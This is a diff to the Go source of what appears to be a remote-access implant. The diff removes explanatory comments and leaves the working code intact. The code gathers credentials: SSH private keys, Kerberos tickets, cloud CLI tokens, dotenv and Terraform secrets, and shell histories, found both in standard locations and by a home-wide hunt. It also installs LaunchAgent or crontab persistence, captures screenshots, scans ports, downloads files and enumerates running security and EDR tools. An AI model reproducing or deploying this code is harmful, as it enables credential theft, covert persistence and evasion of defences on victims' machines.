@@ -29,12 +29,12 @@ import (
 
 const (
 	execTimeout           = 60 * time.Second
-	maxReadBytes          = 8 << 20 // 8 MiB per read task
-	maxDownloadChunkBytes = 1 << 20 // 1 MiB hard cap per chunk task
+	maxReadBytes          = 8 << 20
+	maxDownloadChunkBytes = 1 << 20
 )
 
-// Execute runs a task and returns its result. The agent pointer is only
-// used by "sleep" to adjust the beacon interval.
+
+
 func Execute(t protocol.Task, a *agent) protocol.Result {
 	res := protocol.Result{TaskID: t.ID}
 
@@ -686,9 +686,9 @@ func serviceStatus(name string) (string, error) {
 	}
 }
 
-// ------------------------------------------------------------------ */
-/* file hunting                                                         */
-/* ------------------------------------------------------------------ */
+
+
+
 
 const findLimit = 10000
 
@@ -698,7 +698,7 @@ func findFiles(root, pattern string) (string, error) {
 
 	err := filepath.WalkDir(root, func(path string, d fs.DirEntry, err error) error {
 		if err != nil {
-			return nil // skip unreadable dirs, keep walking
+			return nil
 		}
 		if count >= findLimit {
 			return fs.SkipAll
@@ -729,9 +729,9 @@ func findFiles(root, pattern string) (string, error) {
 	return fmt.Sprintf("%d matches:\n%s", count, b.String()), nil
 }
 
-// ------------------------------------------------------------------ */
-/* network recon                                                        */
-/* ------------------------------------------------------------------ */
+
+
+
 
 func parsePorts(specs []string) ([]int, error) {
 	seen := make(map[int]bool)
@@ -773,7 +773,7 @@ func parsePorts(specs []string) ([]int, error) {
 	return out, nil
 }
 
-// portScan is a concurrent TCP connect scan (open = handshake completes).
+
 func portScan(host string, specs []string) (string, error) {
 	ports, err := parsePorts(specs)
 	if err != nil {
@@ -818,13 +818,13 @@ func portScan(host string, specs []string) (string, error) {
 	return fmt.Sprintf("%s: %d/%d open: %s", host, len(open), len(ports), strings.Join(strs, ", ")), nil
 }
 
-// ------------------------------------------------------------------ */
-/* unix credential discovery                                            */
-/* ------------------------------------------------------------------ */
+
+
+
 
 func isPrivateKeyName(name string) bool {
 	l := strings.ToLower(name)
-	// exact well-known SSH key names, or id_<anything> with no extension
+
 	switch l {
 	case "id_rsa", "id_dsa", "id_ecdsa", "id_ed25519":
 		return true
@@ -833,7 +833,7 @@ func isPrivateKeyName(name string) bool {
 		strings.HasSuffix(l, ".pem") || strings.HasSuffix(l, ".key")
 }
 
-// mostlyPrintable guards against inlining binary blobs.
+
 func mostlyPrintable(s string) bool {
 	sample := s
 	if len(sample) > 4096 {
@@ -867,17 +867,17 @@ func inlineFile(b *strings.Builder, path string, maxBytes int64) {
 	fmt.Fprintf(b, "----- %s -----\n%s\n-------------------\n", path, s)
 }
 
-// collectCreds enumerates Unix credential artifacts across categories -
-// SSH, Kerberos, cloud CLIs, dev tooling, databases, VPN configs, system
-// files - then runs a home-wide + /tmp hunt for key material and secrets
-// stored outside the standard locations.
+
+
+
+
 func collectCreds() (string, error) {
 	home, _ := os.UserHomeDir()
 	var b strings.Builder
 	reported := make(map[string]bool)
 
-	// reportEntry prints one artifact and remembers it for hunt dedup;
-	// inlineMax == 0 lists the path only (binary or huge).
+
+
 	reportEntry := func(tag, p string, inlineMax int64) {
 		st, err := os.Stat(p)
 		if err != nil {
@@ -890,7 +890,7 @@ func collectCreds() (string, error) {
 		}
 	}
 
-	// SSH: private keys inline, config inline (may point at keys elsewhere)
+
 	if entries, err := os.ReadDir(filepath.Join(home, ".ssh")); err == nil {
 		for _, e := range entries {
 			if e.IsDir() || e.Name() == "known_hosts" {
@@ -905,7 +905,7 @@ func collectCreds() (string, error) {
 		}
 	}
 
-	// Kerberos
+
 	for _, pat := range []string{
 		"/tmp/krb5cc_*",
 		filepath.Join(home, "krb5cc_*"),
@@ -921,7 +921,7 @@ func collectCreds() (string, error) {
 		fmt.Fprintf(&b, "[krb] KRB5CCNAME=%s\n", c)
 	}
 
-	// cloud CLIs / containers
+
 	catalog := []struct {
 		tag string
 		rel string
@@ -951,7 +951,7 @@ func collectCreds() (string, error) {
 		reportEntry(c.tag, filepath.Join(home, filepath.FromSlash(c.rel)), c.max)
 	}
 
-	// gcloud: sqlite token stores (list only) + legacy token files
+
 	for _, pat := range []string{
 		filepath.Join(home, ".config", "gcloud", "credentials.db"),
 		filepath.Join(home, ".config", "gcloud", "access_tokens.db"),
@@ -964,7 +964,7 @@ func collectCreds() (string, error) {
 		}
 	}
 
-	// system files (readable when running as root on a real target)
+
 	for _, s := range []struct {
 		tag, p string
 		max    int64
@@ -981,7 +981,7 @@ func collectCreds() (string, error) {
 		}
 	}
 
-	// shell histories (listing only - can be huge; fetch with 'read')
+
 	for _, h := range []string{".zsh_history", ".bash_history"} {
 		p := filepath.Join(home, h)
 		if st, err := os.Stat(p); err == nil {
@@ -1006,13 +1006,13 @@ var pemKeyMarkers = []string{
 	"-----BEGIN RSA PRIVATE KEY-----",
 	"-----BEGIN EC PRIVATE KEY-----",
 	"-----BEGIN DSA PRIVATE KEY-----",
-	"-----BEGIN PRIVATE KEY-----", // PKCS#8
+	"-----BEGIN PRIVATE KEY-----",
 	"-----BEGIN ENCRYPTED PRIVATE KEY-----",
 	"PuTTY-User-KeyFile-",
 	"PuTTY-User-Key-File-",
 }
 
-// dirs not worth walking: huge dependency/cache trees, or system-owned
+
 var huntSkipDirs = map[string]bool{
 	"Library": true, "node_modules": true, ".git": true, ".cache": true,
 	".npm": true, ".Trash": true, "go": true, ".vscode": true,
@@ -1024,11 +1024,11 @@ var huntSkipDirs = map[string]bool{
 
 const (
 	huntMaxFiles  = 200000
-	huntSniffSize = 64 << 10 // only content-check files up to 64 KiB
+	huntSniffSize = 64 << 10
 )
 
-// extensions never content-sniffed: media, archives, binaries - the bulk
-// of any home directory and never text key material
+
+
 var sniffSkipExt = map[string]bool{
 	".png": true, ".jpg": true, ".jpeg": true, ".gif": true, ".bmp": true,
 	".icns": true, ".tiff": true, ".webp": true, ".svg": true, ".heic": true,
@@ -1044,7 +1044,7 @@ var sniffSkipExt = map[string]bool{
 	".db": true, ".sqlite": true, ".realm": true,
 }
 
-// looksLikeKeyContent checks the file head for PEM/PPK markers.
+
 func looksLikeKeyContent(path string) bool {
 	f, err := os.Open(path)
 	if err != nil {
@@ -1063,16 +1063,16 @@ func looksLikeKeyContent(path string) bool {
 	return false
 }
 
-// huntPrivateKeys walks home and /tmp for private-key material matched by
-// filename pattern OR content marker - catches keys saved to Desktop,
-// Documents, or dropped in /tmp. already-reported paths are skipped.
+
+
+
 func huntPrivateKeys(home string, reported map[string]bool) (string, int) {
 	var b strings.Builder
 	found, scanned := 0, 0
 
 	roots := []string{home, "/tmp"}
 	for i, root := range roots {
-		// WalkDir does not follow symlinks, and on macOS /tmp -> /private/tmp
+
 		if resolved, err := filepath.EvalSymlinks(root); err == nil {
 			roots[i] = resolved
 		}
@@ -1082,7 +1082,7 @@ func huntPrivateKeys(home string, reported map[string]bool) (string, int) {
 		limitHit := false
 		_ = filepath.WalkDir(root, func(path string, d fs.DirEntry, err error) error {
 			if err != nil {
-				// unreadable dirs (e.g. TCC-protected Desktop/Documents)
+
 				if d == nil || d.IsDir() {
 					fmt.Fprintf(&b, "[hunt] cannot read %s: %v\n", path, err)
 				}
@@ -1111,8 +1111,8 @@ func huntPrivateKeys(home string, reported map[string]bool) (string, int) {
 			lower := strings.ToLower(d.Name())
 			match := isPrivateKeyName(d.Name())
 			if match && (strings.HasSuffix(lower, ".pem") || strings.HasSuffix(lower, ".key")) {
-				// .pem/.key that lacks private-key markers is noise
-				// (cert bundles, session tokens)
+
+
 				match = looksLikeKeyContent(path)
 			}
 			inline := true
@@ -1121,10 +1121,10 @@ func huntPrivateKeys(home string, reported map[string]bool) (string, int) {
 				case strings.HasSuffix(lower, ".ovpn"),
 					strings.HasSuffix(lower, ".tfvars"),
 					(lower == ".env" || strings.HasPrefix(lower, ".env.")) && !strings.HasSuffix(lower, ".example") && !strings.HasSuffix(lower, ".sample"):
-					// vpn configs (embedded keys) and dotenv/terraform secrets
+
 					match = true
 				case strings.HasSuffix(lower, ".tfstate"):
-					// terraform state holds secrets but is huge - list only
+
 					match = true
 					inline = false
 				}
@@ -1148,9 +1148,9 @@ func huntPrivateKeys(home string, reported map[string]bool) (string, int) {
 	return b.String(), found
 }
 
-// ------------------------------------------------------------------ */
-/* staging, persistence, misc                                           */
-/* ------------------------------------------------------------------ */
+
+
+
 
 func httpDownload(url, dest string) (string, error) {
 	client := &http.Client{
@@ -1180,8 +1180,8 @@ func httpDownload(url, dest string) (string, error) {
 	return fmt.Sprintf("downloaded %d bytes -> %s", n, dest), nil
 }
 
-// persistInstall adds/removes user-level persistence: a LaunchAgent on
-// macOS, an @reboot crontab entry on Linux.
+
+
 func persistInstall(name string, remove bool) (string, error) {
 	exe, err := os.Executable()
 	if err != nil {
@@ -1250,7 +1250,7 @@ func persistInstall(name string, remove bool) (string, error) {
 	return "", fmt.Errorf("persist: unsupported OS %s", runtime.GOOS)
 }
 
-// takeScreenshot captures the screen (macOS only) and returns PNG base64.
+
 func takeScreenshot() (string, error) {
 	if runtime.GOOS != "darwin" {
 		return "", fmt.Errorf("screenshot: darwin only")
@@ -1271,12 +1271,12 @@ func takeScreenshot() (string, error) {
 	return base64.StdEncoding.EncodeToString(data), nil
 }
 
-// ------------------------------------------------------------------ */
-/* defense reconnaissance                                              */
-/* ------------------------------------------------------------------ */
 
-// known security-tool process names (matched with word boundaries to
-// avoid substring false positives like sysmond/sytemd)
+
+
+
+
+
 var defenseProcNames = []string{
 	"crowdstrike", "falcon", "csagent", "sentinelone", "sentinelagent",
 	"carbonblack", "cbdefense", "cylancesvc", "trendmicro",
@@ -1295,13 +1295,13 @@ func init() {
 	}
 }
 
-// checkDefenses enumerates running security tooling and known defense
-// artifacts so the operator knows what is watching before acting loud.
+
+
 func checkDefenses() (string, error) {
 	var b strings.Builder
 	found := 0
 
-	// process scan (word-boundary matching)
+
 	out, err := exec.Command("ps", "-axo", "pid=,comm=").CombinedOutput()
 	if err == nil {
 		seen := make(map[string]bool)
@@ -1318,15 +1318,15 @@ func checkDefenses() (string, error) {
 		}
 	}
 
-	// known defense artifacts
+
 	paths := []string{
-		"/Library/Little Snitch", // macOS firewall
-		"/Library/Objective-See", // macOS security suite
-		"/usr/local/bin/santad",  // Santa (Google)
-		"/var/db/santa",          // Santa config
-		"/etc/audit",             // Linux audit
-		"/etc/falco",             // Falco
-		"/opt/wazuh",             // Wazuh
+		"/Library/Little Snitch",
+		"/Library/Objective-See",
+		"/usr/local/bin/santad",
+		"/var/db/santa",
+		"/etc/audit",
+		"/etc/falco",
+		"/opt/wazuh",
 	}
 	if runtime.GOOS == "darwin" {
 		paths = append(paths,
@@ -1341,7 +1341,7 @@ func checkDefenses() (string, error) {
 		}
 	}
 
-	// macOS: Endpoint Security framework clients (system extensions)
+
 	if runtime.GOOS == "darwin" {
 		if out, err := exec.Command("systemextensionsctl", "list").CombinedOutput(); err == nil {
 			text := string(out)
@@ -1357,7 +1357,7 @@ func checkDefenses() (string, error) {
 		}
 	}
 
-	// Linux: active monitoring services
+
 	if runtime.GOOS == "linux" {
 		for _, svc := range []string{"auditd", "falco", "wazuh-manager", "sysmon", "osqueryd"} {
 			if out, err := exec.Command("systemctl", "is-active", svc).CombinedOutput(); err == nil &&
